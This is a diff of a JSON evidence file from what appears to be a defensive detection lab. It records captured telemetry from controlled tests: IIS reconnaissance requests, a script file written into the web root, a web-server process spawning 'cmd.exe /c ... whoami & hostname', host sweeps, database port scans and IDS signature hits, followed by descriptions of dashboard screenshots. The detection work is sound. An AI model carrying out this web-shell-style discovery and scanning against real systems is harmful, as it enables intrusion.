+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-17.html"
+   }
+  },
+  {
+   "id": "EV-40-23",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-18.html"
+   }
+  },
+  {
+   "id": "EV-40-24",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-19.html"
+   }
+  },
+  {
+   "id": "EV-40-25",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-20.html"
+   }
+  },
+  {
+   "id": "EV-40-26",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-21.html"
+   }
+  },
+  {
+   "id": "EV-40-27",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-22.html"
+   }
+  },
+  {
+   "id": "EV-40-28",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-23.html"
+   }
+  },
+  {
+   "id": "EV-40-29",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-24.html"
+   }
+  },
+  {
+   "id": "EV-41-01",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:25:50.584Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_script_created",
+   "alertId": "A-145",
+   "evidenceId": "EV-41",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "11",
+    "event.action": "FileCreate",
+    "user.name": "SYSTEM",
+    "process.name": "powershell.exe",
+    "file.path": "C:\\inetpub\\detection-test\\default.aspx"
+   }
+  },
+  {
+   "id": "EV-42-01",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:26:48.520Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_server_discovery",
+   "alertId": "A-142",
+   "evidenceId": "EV-42",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "1",
+    "user.name": "detection-test",
+    "process.parent.name": "w3wp.exe",
+    "process.name": "cmd.exe",
+    "process.command_line": "\"cmd.exe\" /c echo detection-test & whoami & hostname"
+   }
+  },
+  {
+   "id": "EV-42-02",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:26:48.562Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_server_discovery",
+   "alertId": "A-142",
+   "evidenceId": "EV-42",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "1",
+    "user.name": "detection-test",
+    "process.parent.name": "cmd.exe",
+    "process.name": "whoami.exe",
+    "process.command_line": "whoami"
+   }
+  },
+  {
+   "id": "EV-43-01",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:31.904Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_attack_signature",
+   "alertId": "A-160",
+   "evidenceId": "EV-43",
+   "fields": {
+    "rule.name": "ET ATTACK_RESPONSE Microsoft CScript Banner Outbound",
+    "rule.category": "Successful Administrator Privilege Gain",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "22"
+   }
+  },
+  {
+   "id": "EV-44-01",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:09:46.382Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_host_sweep",
+   "alertId": "A-168",
+   "evidenceId": "EV-44",
+   "fields": {
+    "suricata.eve.event_type": "flow",
+    "source.ip": "192.0.2.10",
+    "source.port": "37226",
+    "destination.ip": "192.0.2.11",
+    "destination.port": "135",
+    "network.packets": "6"
+   }
+  },
+  {
+   "id": "EV-44-02",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:09:47.382Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_host_sweep",
+   "alertId": "A-168",
+   "evidenceId": "EV-44",
+   "fields": {
+    "suricata.eve.event_type": "flow",
+    "source.ip": "192.0.2.10",
+    "source.port": "43272",
+    "destination.ip": "192.0.2.12",
+    "destination.port": "135",
+    "network.packets": "6"
+   }
+  },
+  {
+   "id": "EV-44-03",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:09:48.382Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_host_sweep",
+   "alertId": "A-168",
+   "evidenceId": "EV-44",
+   "fields": {
+    "suricata.eve.event_type": "flow",
+    "source.ip": "192.0.2.10",
+    "source.port": "47372",
+    "destination.ip": "192.0.2.13",
+    "destination.port": "135",
+    "network.packets": "6"
+   }
+  },
+  {
+   "id": "EV-44-04",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:09:49.633Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_host_sweep",
+   "alertId": "A-168",
+   "evidenceId": "EV-44",
+   "fields": {
+    "suricata.eve.event_type": "flow",
+    "source.ip": "192.0.2.10",
+    "source.port": "54194",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "20001",
+    "network.packets": "2"
+   }
+  },
+  {
+   "id": "EV-44-05",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:22.569Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_host_sweep",
+   "alertId": "A-168",
+   "evidenceId": "EV-44",
+   "fields": {
+    "suricata.eve.event_type": "flow",
+    "source.ip": "192.0.2.10",
+    "source.port": "37226",
+    "destination.ip": "192.0.2.11",
+    "destination.port": "135",
+    "network.packets": "1"
+   }
+  },
+  {
+   "id": "EV-44-06",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:24.568Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_host_sweep",
+   "alertId": "A-168",
+   "evidenceId": "EV-44",
+   "fields": {
+    "suricata.eve.event_type": "flow",
+    "source.ip": "192.0.2.10",
+    "source.port": "47372",
+    "destination.ip": "192.0.2.13",
+    "destination.port": "135",
+    "network.packets": "1"
+   }
+  },
+  {
+   "id": "EV-44-07",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:26.567Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_host_sweep",
+   "alertId": "A-168",
+   "evidenceId": "EV-44",
+   "fields": {
+    "suricata.eve.event_type": "flow",
+    "source.ip": "192.0.2.10",
+    "source.port": "43272",
+    "destination.ip": "192.0.2.12",
+    "destination.port": "135",
+    "network.packets": "1"
+   }
+  },
+  {
+   "id": "EV-45-01",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:31.904Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_many_signatures",
+   "alertId": "A-167",
+   "evidenceId": "EV-45",
+   "fields": {
+    "rule.id": "2020084",
+    "rule.name": "ET ATTACK_RESPONSE Microsoft Powershell Banner Outbound",
+    "rule.category": "Successful Administrator Privilege Gain",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "22"
+   }
+  },
+  {
+   "id": "EV-45-02",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:31.904Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_many_signatures",
+   "alertId": "A-167",
+   "evidenceId": "EV-45",
+   "fields": {
+    "rule.id": "2020085",
+    "rule.name": "ET ATTACK_RESPONSE Microsoft CScript Banner Outbound",
+    "rule.category": "Successful Administrator Privilege Gain",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "22"
+   }
+  },
+  {
+   "id": "EV-45-03",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:31.904Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_many_signatures",
+   "alertId": "A-167",
+   "evidenceId": "EV-45",
+   "fields": {
+    "rule.id": "2020086",
+    "rule.name": "ET ATTACK_RESPONSE Microsoft WMIC Prompt Outbound",
+    "rule.category": "Successful Administrator Privilege Gain",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "22"
+   }
+  },
+  {
+   "id": "EV-45-04",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:31.904Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_many_signatures",
+   "alertId": "A-167",
+   "evidenceId": "EV-45",
+   "fields": {
+    "rule.id": "2020088",
+    "rule.name": "ET ATTACK_RESPONSE SysInternals sc.exe Output Outbound",
+    "rule.category": "Successful Administrator Privilege Gain",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "22"
+   }
+  },
+  {
+   "id": "EV-45-05",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:31.904Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_many_signatures",
+   "alertId": "A-167",
+   "evidenceId": "EV-45",
+   "fields": {
+    "rule.id": "2019284",
+    "rule.name": "ET ATTACK_RESPONSE Output of id command from HTTP server",
+    "rule.category": "Potentially Bad Traffic",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "22"
+   }
+  },
+  {
+   "id": "EV-45-06",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:31.904Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_many_signatures",
+   "alertId": "A-167",
+   "evidenceId": "EV-45",
+   "fields": {
+    "rule.id": "2100498",
+    "rule.name": "GPL ATTACK_RESPONSE id check returned root",
+    "rule.category": "Potentially Bad Traffic",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "22"
+   }
+  },
+  {
+   "id": "EV-46-01",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T16:35:42.887Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_service_enumeration",
+   "alertId": "A-283",
+   "evidenceId": "EV-46",
+   "fields": {
+    "rule.name": "ET SCAN Suspicious inbound to mySQL port 3306",
+    "rule.category": "Potentially Bad Traffic",
+    "source.ip": "203.0.113.254",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "3306"
+   }
+  },
+  {
+   "id": "EV-46-02",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T16:35:42.898Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_service_enumeration",
+   "alertId": "A-283",
+   "evidenceId": "EV-46",
+   "fields": {
+    "rule.name": "ET SCAN Suspicious inbound to PostgreSQL port 5432",
+    "rule.category": "Potentially Bad Traffic",
+    "source.ip": "203.0.113.254",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "5432"
+   }
+  },
+  {
+   "id": "EV-46-03",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T16:35:42.918Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_service_enumeration",
+   "alertId": "A-283",
+   "evidenceId": "EV-46",
+   "fields": {
+    "rule.name": "ET SCAN Suspicious inbound to MSSQL port 1433",
+    "rule.category": "Potentially Bad Traffic",
+    "source.ip": "203.0.113.254",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "1433"
+   }
+  },
+  {
+   "id": "EV-47-01",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T11:10:11.145Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "ids_smb_probe",
+   "alertId": "A-166",
+   "evidenceId": "EV-47",
+   "fields": {
+    "rule.name": "Lab IDS SMB probe that offers only version 1",
+    "rule.category": "Attempted Information Leak",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.13",
+    "destination.port": "445"
    }
   },
   {
@@ -10173,20 +11345,6 @@
    }
   },
   {
-   "id": "T-122",
-   "basis": "traced",
-   "category": "sysmon",
-   "timestamp": "2026-12-24T08:06:56.360Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 3,
-   "ruleId": "smb_many_targets",
-   "alertId": "A-122",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02"
-   }
-  },
-  {
    "id": "T-123",
    "basis": "traced",
    "category": "windows-security",
@@ -10360,66 +11518,6 @@
    }
   },
   {
-   "id": "T-140",
-   "basis": "traced",
-   "category": "iis",
-   "timestamp": "2026-12-24T08:26:48.000Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 1,
-   "ruleId": "web_expression_injection",
-   "alertId": "A-140",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02",
-    "source.ip": "192.0.2.10",
-    "destination.ip": "192.0.2.12"
-   }
-  },
-  {
-   "id": "T-141",
-   "basis": "traced",
-   "category": "iis",
-   "timestamp": "2026-12-24T08:26:48.000Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 1,
-   "ruleId": "web_path_traversal",
-   "alertId": "A-141",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02",
-    "source.ip": "192.0.2.10",
-    "destination.ip": "192.0.2.12"
-   }
-  },
-  {
-   "id": "T-142",
-   "basis": "traced",
-   "category": "sysmon",
-   "timestamp": "2026-12-24T08:26:48.520Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 2,
-   "ruleId": "web_server_discovery",
-   "alertId": "A-142",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02"
-   }
-  },
-  {
-   "id": "T-145",
-   "basis": "traced",
-   "category": "sysmon",
-   "timestamp": "2026-12-24T08:25:50.584Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 1,
-   "ruleId": "web_script_created",
-   "alertId": "A-145",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02"
-   }
-  },
-  {
    "id": "T-146",
    "basis": "traced",
    "category": "sysmon",
@@ -10431,51 +11529,6 @@
    "evidenceId": null,
    "fields": {
     "host.name": "ENDPOINT-02"
-   }
-  },
-  {
-   "id": "T-148",
-   "basis": "traced",
-   "category": "iis",
-   "timestamp": "2026-12-24T08:26:48.000Z",
-   "endpointId": null,
-   "count": 29,
-   "ruleId": "web_reconnaissance",
-   "alertId": "A-148",
-   "evidenceId": null,
-   "fields": {
-    "source.ip": "192.0.2.10"
-   }
-  },
-  {
-   "id": "T-149",
-   "basis": "traced",
-   "category": "network",
-   "timestamp": "2026-12-24T08:26:48.809Z",
-   "endpointId": null,
-   "count": 1,
-   "ruleId": "iis_cookieless_traversal",
-   "alertId": "A-149",
-   "evidenceId": null,
-   "fields": {
-    "source.ip": "192.0.2.10",
-    "destination.ip": "192.0.2.12"
-   }
-  },
-  {
-   "id": "T-150",
-   "basis": "traced",
-   "category": "iis",
-   "timestamp": "2026-12-24T08:26:48.000Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 2,
-   "ruleId": "iis_short_name_then_partial",
-   "alertId": "A-150",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02",
-    "source.ip": "192.0.2.10",
-    "destination.ip": "192.0.2.12"
    }
   },
   {
@@ -10509,20 +11562,6 @@
    }
   },
   {
-   "id": "T-153",
-   "basis": "traced",
-   "category": "sysmon",
-   "timestamp": "2026-12-24T08:26:23.699Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 1,
-   "ruleId": "iis_vb_compilation",
-   "alertId": "A-153",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02"
-   }
-  },
-  {
    "id": "T-155",
    "basis": "traced",
    "category": "network",
@@ -10550,51 +11589,6 @@
    "fields": {
     "source.ip": "192.0.2.10",
     "destination.ip": "192.0.2.12"
-   }
-  },
-  {
-   "id": "T-158",
-   "basis": "traced",
-   "category": "iis",
-   "timestamp": "2026-12-24T08:26:48.000Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 1,
-   "ruleId": "nemesiis_request",
-   "alertId": "A-158",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02",
-    "source.ip": "192.0.2.10",
-    "destination.ip": "192.0.2.12"
-   }
-  },
-  {
-   "id": "T-159",
-   "basis": "traced",
-   "category": "sysmon",
-   "timestamp": "2026-12-24T08:26:23.699Z",
-   "endpointId": "ENDPOINT-02",
-   "count": 2,
-   "ruleId": "iis_compile_then_child",
-   "alertId": "A-159",
-   "evidenceId": null,
-   "fields": {
-    "host.name": "ENDPOINT-02"
-   }
-  },
-  {
-   "id": "T-160",
-   "basis": "traced",
-   "category": "network",
-   "timestamp": "2026-12-24T11:10:31.904Z",
-   "endpointId": null,
-   "count": 1,
-   "ruleId": "ids_attack_signature",
-   "alertId": "A-160",
-   "evidenceId": null,
-   "fields": {
-    "source.ip": "192.0.2.10",
-    "destination.ip": "192.0.2.14"
    }
   },
   {
@@ -10670,50 +11664,6 @@
    "fields": {
     "source.ip": "192.0.2.10",
     "destination.ip": "192.0.2.14"
-   }
-  },
-  {
-   "id": "T-166",
-   "basis": "traced",
-   "category": "network",
-   "timestamp": "2026-12-24T11:10:11.145Z",
-   "endpointId": null,
-   "count": 1,
-   "ruleId": "ids_smb_probe",
-   "alertId": "A-166",
-   "evidenceId": null,
-   "fields": {
-    "source.ip": "192.0.2.10",
-    "destination.ip": "192.0.2.13"
-   }
-  },
-  {
-   "id": "T-167",
-   "basis": "traced",
-   "category": "network",
-   "timestamp": "2026-12-24T11:10:31.904Z",
-   "endpointId": null,
-   "count": 6,
-   "ruleId": "ids_many_signatures",
-   "alertId": "A-167",
-   "evidenceId": null,
-   "fields": {
-    "source.ip": "192.0.2.10",
-    "destination.ip": "192.0.2.14"
-   }
-  },
-  {
-   "id": "T-168",
-   "basis": "traced",
-   "category": "network",
-   "timestamp": "2026-12-24T11:09:46.382Z",
-   "endpointId": null,
-   "count": 7,
-   "ruleId": "ids_host_sweep",
-   "alertId": "A-168",
-   "evidenceId": null,
-   "fields": {
-    "source.ip": "192.0.2.10"
    }
   },
   {
@@ -11089,21 +12039,6 @@
    "evidenceId": null,
    "fields": {
     "host.name": "ENDPOINT-03"
-   }
-  },
-  {
-   "id": "T-283",
-   "basis": "traced",
-   "category": "network",
-   "timestamp": "2026-12-24T16:35:42.887Z",
-   "endpointId": null,
-   "count": 3,
-   "ruleId": "ids_service_enumeration",
-   "alertId": "A-283",
-   "evidenceId": null,
-   "fields": {
-    "source.ip": "203.0.113.254",
-    "destination.ip": "192.0.2.14"
    }
   },
   {
@@ -14684,16 +15619,16 @@
    "id": "EV-01",
    "kind": "overview",
    "title": "Security operations dashboard",
-   "captured": "2026-12-22",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Dashboard",
      "file": "security-operations-overview.png",
      "width": 2400,
-     "height": 1904
+     "height": 2114
     }
    ],
-   "text": "Alerts by severity, rule, endpoint and source during a controlled test of the first eight rules.",
+   "text": "Alerts by severity, rule, endpoint and source during a controlled test of the first eight rules. Time range: 22 December 2026, 14:30 to 15:00 UTC. The table of single alerts further down the page is not in the picture.",
    "limit": "Shows an early state with 8 rules and 3 endpoints. Rule versions have changed since.",
    "validation": "55 alerts of three rounds of tests with the first eight rules",
    "ruleId": null,
@@ -14706,17 +15641,17 @@
    "id": "EV-02",
    "kind": "overview",
    "title": "The 36 active detection rules",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Rule list",
      "file": "detection-rules.png",
-     "width": 2520,
-     "height": 4350
+     "width": 2400,
+     "height": 4080
     }
    ],
    "text": "The rule list in Kibana, filtered to enabled rules. Kibana holds 37 rules: these 36 and the retired Outlook rule, which is switched off.",
-   "limit": "Shows that rules run, not that they are validated. The notice at the top reports gaps in rule runs, probably from times when the lab was switched off.",
+   "limit": "Shows that rules run, not that they are validated. The state is that of 25 December 2026. On 24 December the page also reported gaps in rule runs, probably from times when the lab was switched off.",
    "validation": "36 of 37 rules switched on; last run succeeded",
    "ruleId": null,
    "runId": null,
@@ -14728,18 +15663,114 @@
    "id": "EV-03",
    "kind": "overview",
    "title": "SOC operations dashboard",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Dashboard",
      "file": "soc-operations.png",
-     "width": 1680,
-     "height": 4570
+     "width": 2400,
+     "height": 1626
     }
    ],
-   "text": "Events, logons, PowerShell, services, network, web attack and IDS alerts since 20 December 2026. Taken in the morning of 24 December, so it shows 374 alerts and not the later tests. In this public copy two names of invented test accounts were replaced on 25 December by `lab-user-01` and `lab-user-02` (three table cells); nothing else was changed. The original is kept in the private evidence.",
-   "limit": "Most activity comes from controlled tests. The page is long; open the picture to read details.",
-   "validation": "30 of 30 panels with stored data",
+   "text": "Events, alerts and hosts from 20 December 2026 to the morning of 24 December, so it shows 374 alerts and not the later tests. The picture ends above the panels on logons and accounts, because their tables name two invented test accounts that have no alias.",
+   "limit": "Most activity comes from controlled tests. Shows the upper part of the dashboard only.",
+   "validation": "Upper 10 panels, with stored data",
+   "ruleId": null,
+   "runId": null,
+   "scenario": null,
+   "alertRef": null,
+   "alertId": null
+  },
+  {
+   "id": "EV-26",
+   "kind": "overview",
+   "title": "Nessus scan of test S23",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Scan summary",
+     "file": "ev-26-nessus-scan-summary.png",
+     "width": 2400,
+     "height": 1050
+    },
+    {
+     "label": "Findings",
+     "file": "ev-26-nessus-scan-findings.png",
+     "width": 2400,
+     "height": 2250
+    },
+    {
+     "label": "Scanned host",
+     "file": "ev-26-nessus-host-redacted.png",
+     "width": 2400,
+     "height": 1050
+    },
+    {
+     "label": "Target configuration",
+     "file": "ev-26-nessus-target-redacted.png",
+     "width": 2400,
+     "height": 1440
+    }
+   ],
+   "text": "The scan of the domain controller (`192.0.2.11`) in Nessus itself: summary, findings, scanned host and target configuration. Nessus lists 27 rows, all of the level \"Info\". Two rows are groups of 5 and 2 findings, which makes 32 different findings. The host page counts 46, because some findings were reported more than once. Target address redacted for privacy.",
+   "limit": "Not proof of a secure server: the scan had no credentials, looked at four ports and used safe checks only. \"Fail\" under Auth on the host page fits a scan without credentials. The result files show real addresses and machine names, so they stay private (investigation).",
+   "validation": "Completed, 24 December 2026, 12:47 to 12:55 UTC; target checked privately",
+   "ruleId": null,
+   "runId": null,
+   "scenario": null,
+   "alertRef": null,
+   "alertId": null
+  },
+  {
+   "id": "EV-30",
+   "kind": "overview",
+   "title": "Demonstration case in Kibana",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Case list",
+     "file": "ev-30-case-list.png",
+     "width": 2400,
+     "height": 1350
+    },
+    {
+     "label": "Case details",
+     "file": "ev-30-case-details.png",
+     "width": 2400,
+     "height": 2130
+    }
+   ],
+   "text": "A case created on 25 December 2026 to show case handling, after the tests. It describes the alert of EV-28 with notes and a conclusion.",
+   "limit": "A demonstration: no case existed during the tests. The alert is named by its ID and not attached, because attaching would change the stored alert. So Kibana counts 0 alerts in the case (investigation).",
+   "validation": "Facts taken from the published investigation of S11",
+   "ruleId": null,
+   "runId": null,
+   "scenario": null,
+   "alertRef": null,
+   "alertId": null
+  },
+  {
+   "id": "EV-31",
+   "kind": "overview",
+   "title": "Elastic Fleet Agent Health and Inventory",
+   "captured": "2026-12-25",
+   "images": [
+    {
+     "label": "Agent inventory",
+     "file": "ev-31-fleet-agent-list.png",
+     "width": 2400,
+     "height": 1350
+    },
+    {
+     "label": "Agent health summary",
+     "file": "ev-31-fleet-agent-health.png",
+     "width": 2400,
+     "height": 591
+    }
+   ],
+   "text": "The agent page of Fleet in two pictures. The inventory shows five Elastic Agents with their aliases and policies, all reporting Healthy: the four machines of the lab and the Fleet Server. The health summary shows the overall count, 5 healthy and 0 in every other state. The aliases are Fleet tags, and the original host names above them are hidden for privacy.",
+   "limit": "One moment on 25 December 2026. The tags were added that day for this picture; no machine was renamed for it. In the other pictures `VANTAGE-DC01` is `AD-SERVER-01`, `VANTAGE-WIN10-01` is `ENDPOINT-01`, `VANTAGE-WIN11-01` is `ENDPOINT-02` and `VANTAGE-LINUX01` is `ENDPOINT-03`; `VANTAGE-SIEM` is the Fleet Server. Kali is not among them, because it has no agent.",
+   "validation": "5 of 5 agents healthy",
    "ruleId": null,
    "runId": null,
    "scenario": null,
@@ -14750,19 +15781,19 @@
    "id": "EV-04",
    "kind": "detection",
    "title": "Windows PowerShell Encoded Command Switch",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-04-encoded-powershell-alert.png",
-     "width": 600,
-     "height": 1812
+     "width": 2400,
+     "height": 2144
     },
     {
      "label": "Source event",
      "file": "ev-04-encoded-powershell-event.png",
-     "width": 2094,
-     "height": 258
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "PowerShell was started with the switch `-EncodedCommand`, which hides the command from a quick look. The decoded text only prints the date.",
@@ -14778,19 +15809,19 @@
    "id": "EV-05",
    "kind": "detection",
    "title": "Windows Failed Logon Event",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-05-domain-failed-logon-alert.png",
-     "width": 600,
-     "height": 1678
+     "width": 2400,
+     "height": 2012
     },
     {
      "label": "Source event",
      "file": "ev-05-domain-failed-logon-event.png",
-     "width": 2094,
-     "height": 200
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "The domain controller refused a Kerberos logon from Windows 11: event 4771 with status `0x18`, wrong password.",
@@ -14806,19 +15837,19 @@
    "id": "EV-06",
    "kind": "detection",
    "title": "Windows Failed Logons by Source",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-06-repeated-failed-logons-alert.png",
-     "width": 600,
-     "height": 1748
+     "width": 2400,
+     "height": 2081
     },
     {
      "label": "Source event",
      "file": "ev-06-repeated-failed-logons-event.png",
-     "width": 2094,
-     "height": 544
+     "width": 2400,
+     "height": 1320
     }
    ],
    "text": "The same six failures counted by source address: six events in one alert, instead of six alerts to read.",
@@ -14834,19 +15865,19 @@
    "id": "EV-07",
    "kind": "detection",
    "title": "Windows Account Created",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-07-account-created-alert.png",
-     "width": 600,
-     "height": 1492
+     "width": 2400,
+     "height": 1826
     },
     {
      "label": "Source event",
      "file": "ev-07-account-created-event.png",
-     "width": 2094,
-     "height": 171
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "A test account was created in the domain (event 4720) and deleted after the test.",
@@ -14862,19 +15893,19 @@
    "id": "EV-08",
    "kind": "detection",
    "title": "Windows Security Group Membership Changed",
-   "captured": "2026-12-24",
+   "captured": "2026-12-25",
    "images": [
     {
      "label": "Alert",
      "file": "ev-08-group-membership-alert.png",
-     "width": 600,
-     "height": 1678
+     "width": 2400,
+     "height": 2012
     },
     {
      "label": "Source event",
      "file": "ev-08-group-membership-event.png",
-     "width": 2094,
-     "height": 228
+     "width": 2400,
+     "height": 930
     }
    ],
    "text": "The test account was added to a domain group (event 4728).",
@@ -14890,19 +15921,19 @@
    "id": "EV-09",
    "kind": "detection",
    "title": "Windows Service Installation",
-   "captured": "2026-12-24",
